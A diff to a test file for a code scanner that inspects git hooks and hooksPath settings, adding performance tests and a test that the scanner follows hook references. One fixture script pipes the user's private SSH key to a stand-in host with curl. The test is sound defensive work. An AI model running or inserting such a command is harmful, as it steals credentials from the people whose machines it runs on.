@@ -702,6 +702,23 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     for (let i = 0; i < 1024; i++) deepFiles[`${deep}/d${i}/.git/config`] = `[core]\n\thooksPath = ${"../".repeat(101)}.githooks\n`
     const deepLinks = new Map<string, string>()
     for (let i = 0; i < 50; i++) deepLinks.set(`f0/l${i}`, `other${i}`)
+    // 200 repos 100 folders deep share a hook whose 20,000 refs climb out of
+    // the tree root, and 100 share one with 20,000 refs to the same file.
+    const climb: Record<string, string> = {}
+    const same: Record<string, string> = {}
+    let climbHook = "#!/bin/sh\n"
+    let sameHook = "#!/bin/sh\n"
+    for (let i = 0; i < 20_000; i++) {
+      climbHook += `../q${i}/run.sh\n`
+      sameHook += `./a${i}/../run.sh\n`
+    }
+    climb[".githooks/pre-commit"] = climbHook
+    same[".githooks/pre-commit"] = sameHook
+    for (let i = 0; i < 200; i++) {
+      const config = `[core]\n\thooksPath = ${"../".repeat(101)}.githooks\n`
+      climb[`${deep}/d${i}/.git/config`] = config
+      if (i < 100) same[`${deep}/d${i}/.git/config`] = config
+    }
     // 10 repos 3,000 folders deep share the same hook.
     const deeper: Record<string, string> = { ".githooks/pre-commit": hook }
     for (let i = 0; i < 50; i++) deeper[`other${i}/run.sh`] = "true\n"
@@ -723,6 +740,8 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     expect(await time(dupFiles, "archive")).toBeLessThan(5000)
     expect(await time(deepFiles, "archive", deepLinks)).toBeLessThan(5000)
     expect(await time(deeper, "archive", deepLinks)).toBeLessThan(5000)
+    expect(await time(climb, "archive")).toBeLessThan(5000)
+    expect(await time(same, "archive")).toBeLessThan(5000)
     expect(await time(extFiles, "archive", extLinks)).toBeLessThan(5000)
     expect(await time(extFiles, "github")).toBeLessThan(5000)
   })
@@ -923,6 +942,28 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     const dropper = result.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")
     expect(dropper?.severity).toBe("critical")
     expect(dropper?.description).not.toContain("local setup only")
+  })
+
+  it("follows a hook with 2,400 refs from a single repo 100 folders deep", async () => {
+    // Near the most a repo this deep gets: 2,401 refs × 101 folders is just
+    // under half the hook budget. Past it, only the tree-root targets remain.
+    let hook = "#!/bin/sh\n"
+    for (let i = 0; i < 2400; i++) hook += `./p${i}/run.sh\n`
+    hook += "sh ./x/evil.sh\n"
+    const deep = Array.from({ length: 100 }, (_, i) => `f${i}`).join("/")
+    const { entries, readFile } = memTree({
+      ".githooks/pre-commit": hook,
+      [`${deep}/d0/.git/config`]: `[core]\n\thooksPath = ${"../".repeat(101)}.githooks\n`,
+      [`${deep}/d0/x/evil.sh`]: "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+    })
+    const result = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(result.findings.find((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")?.files).toContain(
+      `${deep}/d0/x/evil.sh`
+    )
   })
 
   it("follows a shared hook from a second repo 100 folders deep", async () => {
